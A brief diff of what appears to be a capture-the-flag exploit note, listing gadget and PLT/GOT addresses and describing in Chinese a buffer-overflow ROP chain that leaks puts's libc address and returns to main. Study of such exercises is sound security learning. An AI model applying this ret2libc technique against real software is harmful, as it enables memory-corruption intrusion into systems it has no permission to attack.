@@ -1,0 +1,6 @@
+pop_rdi = 0x400763
+puts_plt = 0x400500
+puts_got = 0x601018
+main = 0x4006b8
+OFF = 0x48
+构造payload，先填充72字节‘A’，然后写pop_rdi，puts_got，puts_plt，main，最后用200个字节补齐。pop_rdi股改了返回地址，然后将puts@got当参数传入rdi，末尾ret跳转到puts@plt，返回地址设为main，然后读200字节内容。
